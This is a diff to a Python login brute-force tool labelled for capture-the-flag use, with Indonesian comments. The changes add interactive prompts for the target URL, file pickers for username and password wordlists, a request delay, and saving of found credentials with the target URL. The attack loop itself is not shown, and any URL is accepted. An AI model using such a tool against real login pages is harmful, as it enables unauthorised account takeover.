@@ -3,7 +3,9 @@ import requests
 from requests.adapters import HTTPAdapter
 from urllib3.util.retry import Retry
 import time
+import os
 from colorama import Fore, Style, init
+from tkinter import Tk, filedialog
 
 # Inisialisasi colorama untuk Windows
 init(autoreset=True)
@@ -47,7 +49,7 @@ class CTFBruteForce:
                 for row in csv_reader:
                     if row:  # Pastikan baris tidak kosong
                         data.append(row[0].strip())
-            print(f"{Fore.GREEN}[+] Berhasil memuat {len(data)} entries dari {filename}")
+            print(f"{Fore.GREEN}[+] Berhasil memuat {len(data)} entries dari {os.path.basename(filename)}")
             return data
         except FileNotFoundError:
             print(f"{Fore.RED}[!] File tidak ditemukan: {filename}")
@@ -195,17 +197,40 @@ class CTFBruteForce:
     def save_results(self, username, password):
         """Menyimpan hasil ke file"""
         try:
-            with open('D:\\data\\found_credentials.txt', 'a') as f:
+            # Simpan di folder yang sama dengan script
+            output_file = os.path.join(os.getcwd(), 'found_credentials.txt')
+            with open(output_file, 'a', encoding='utf-8') as f:
                 f.write(f"Username: {username}\n")
                 f.write(f"Password: {password}\n")
                 f.write(f"Timestamp: {time.strftime('%Y-%m-%d %H:%M:%S')}\n")
+                f.write(f"Target: {self.target_url}\n")
                 f.write("-" * 40 + "\n")
-            print(f"{Fore.GREEN}[+] Hasil disimpan ke found_credentials.txt")
+            print(f"{Fore.GREEN}[+] Hasil disimpan ke {output_file}")
         except Exception as e:
             print(f"{Fore.RED}[!] Error menyimpan hasil: {str(e)}")
 
 
-def main():
+def select_file(title, initial_dir="D:\\data"):
+    """Membuka dialog untuk memilih file"""
+    root = Tk()
+    root.withdraw()  # Sembunyikan window utama
+    root.attributes('-topmost', True)  # Tampilkan dialog di atas
+    
+    # Cek apakah initial_dir ada, jika tidak gunakan current directory
+    if not os.path.exists(initial_dir):
+        initial_dir = os.getcwd()
+    
+    file_path = filedialog.askopenfilename(
+        title=title,
+        initialdir=initial_dir,
+        filetypes=[("CSV files", "*.csv"), ("All files", "*.*")]
+    )
+    root.destroy()
+    return file_path
+
+
+def get_user_input():
+    """Mendapatkan input dari user"""
     print(f"{Fore.MAGENTA}")
     print("""
     ╔═══════════════════════════════════════╗
@@ -215,23 +240,113 @@ def main():
     """)
     print(Style.RESET_ALL)
     
-    # KONFIGURASI - SESUAIKAN DENGAN TARGET CTF ANDA
-    TARGET_URL = "http://TARGET_IP:PORT/login"  # Ganti dengan URL target
-    USERNAME_FILE = "D:\\data\\Username.csv"
-    PASSWORD_FILE = "D:\\data\\Password.csv"
-    DELAY = 0.5  # Delay antar request (detik)
+    # Input Target URL
+    print(f"{Fore.CYAN}{'='*60}")
+    print(f"{Fore.CYAN}KONFIGURASI SERANGAN")
+    print(f"{Fore.CYAN}{'='*60}\n")
     
-    print(f"{Fore.YELLOW}[!] PENTING: Pastikan Anda sudah mengkonfigurasi:")
-    print(f"{Fore.YELLOW}    1. TARGET_URL pada script")
-    print(f"{Fore.YELLOW}    2. Field names pada fungsi attempt_login()")
-    print(f"{Fore.YELLOW}    3. Success indicators sesuai response website")
+    while True:
+        target_url = input(f"{Fore.YELLOW}[?] Masukkan URL Target CTF (contoh: http://10.10.10.123:8080/login): {Fore.WHITE}")
+        target_url = target_url.strip()
+        
+        if target_url:
+            # Validasi format URL dasar
+            if target_url.startswith(('http://', 'https://')):
+                break
+            else:
+                print(f"{Fore.RED}[!] URL harus dimulai dengan http:// atau https://")
+        else:
+            print(f"{Fore.RED}[!] URL tidak boleh kosong!")
     
-    input(f"\n{Fore.CYAN}Tekan ENTER untuk melanjutkan...")
+    print(f"{Fore.GREEN}[+] Target URL: {target_url}\n")
+    
+    # Pilih file Username.csv
+    print(f"{Fore.YELLOW}[?] Silakan pilih file Username.csv...")
+    time.sleep(1)
+    username_file = select_file("Pilih file Username.csv")
+    
+    if not username_file or not os.path.exists(username_file):
+        print(f"{Fore.RED}[!] File username tidak dipilih atau tidak ditemukan!")
+        return None, None, None
+    
+    print(f"{Fore.GREEN}[+] File Username: {username_file}\n")
+    
+    # Pilih file Password.csv
+    print(f"{Fore.YELLOW}[?] Silakan pilih file Password.csv...")
+    time.sleep(1)
+    
+    # Gunakan folder yang sama dengan username file sebagai initial dir
+    username_dir = os.path.dirname(username_file)
+    password_file = select_file("Pilih file Password.csv", username_dir)
+    
+    if not password_file or not os.path.exists(password_file):
+        print(f"{Fore.RED}[!] File password tidak dipilih atau tidak ditemukan!")
+        return None, None, None
+    
+    print(f"{Fore.GREEN}[+] File Password: {password_file}\n")
+    
+    # Input delay
+    while True:
+        try:
+            delay_input = input(f"{Fore.YELLOW}[?] Delay antar request (detik) [default: 0.5]: {Fore.WHITE}")
+            if delay_input.strip() == "":
+                delay = 0.5
+                break
+            delay = float(delay_input)
+            if delay >= 0:
+                break
+            else:
+                print(f"{Fore.RED}[!] Delay harus bernilai positif!")
+        except ValueError:
+            print(f"{Fore.RED}[!] Input harus berupa angka!")
+    
+    print(f"{Fore.GREEN}[+] Delay: {delay} detik\n")
+    
+    # Konfirmasi
+    print(f"{Fore.CYAN}{'='*60}")
+    print(f"{Fore.CYAN}RINGKASAN KONFIGURASI")
+    print(f"{Fore.CYAN}{'='*60}")
+    print(f"{Fore.WHITE}Target URL    : {Fore.YELLOW}{target_url}")
+    print(f"{Fore.WHITE}Username File : {Fore.YELLOW}{username_file}")
+    print(f"{Fore.WHITE}Password File : {Fore.YELLOW}{password_file}")
+    print(f"{Fore.WHITE}Delay         : {Fore.YELLOW}{delay} detik")
+    print(f"{Fore.CYAN}{'='*60}\n")
+    
+    confirm = input(f"{Fore.YELLOW}[?] Lanjutkan serangan? (y/n): {Fore.WHITE}").lower()
+    
+    if confirm != 'y':
+        print(f"{Fore.RED}[!] Serangan dibatalkan.")
+        return None, None, None
+    
+    return target_url, username_file, password_file, delay
+
+
+def main():
+    # Dapatkan input dari user
+    result = get_user_input()
+    
+    if result[0] is None:
+        print(f"\n{Fore.RED}[!] Program dihentikan.")
+        return
+    
+    target_url, username_file, password_file, delay = result
+    
+    print(f"\n{Fore.GREEN}[+] Memulai serangan...\n")
+    time.sleep(1)
     
     # Inisialisasi dan jalankan attack
-    bruteforcer = CTFBruteForce(TARGET_URL, USERNAME_FILE, PASSWORD_FILE)
-    bruteforcer.start_attack(delay=DELAY)
+    bruteforcer = CTFBruteForce(target_url, username_file, password_file)
+    bruteforcer.start_attack(delay=delay)
+    
+    print(f"\n{Fore.CYAN}[*] Program selesai. Tekan ENTER untuk keluar...")
+    input()
 
 
 if __name__ == "__main__":
-    main()
+    try:
+        main()
+    except KeyboardInterrupt:
+        print(f"\n\n{Fore.RED}[!] Program dihentikan oleh user (Ctrl+C)")
+    except Exception as e:
+        print(f"\n{Fore.RED}[!] Error: {str(e)}")
+        input(f"\n{Fore.CYAN}Tekan ENTER untuk keluar...")
